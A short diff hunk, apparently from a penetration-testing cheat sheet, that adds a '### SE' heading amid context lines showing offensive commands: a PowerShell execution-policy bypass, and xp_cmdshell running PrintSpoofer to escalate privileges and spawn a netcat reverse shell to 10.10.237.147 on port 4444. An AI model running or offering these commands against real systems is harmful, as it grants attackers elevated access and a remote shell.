@@ -2208,6 +2208,8 @@ powershell -ep bypass
 xp_cmdshell "C:\Users\Public\PrintSpoofer64.exe -c C:\Users\Public\nc.exe 10.10.237.147 4444 -e cmd.exe"
 PrintSpoofer64.exe -i -c cmd.exe
 
+### SE
+
 
 #### History!
 
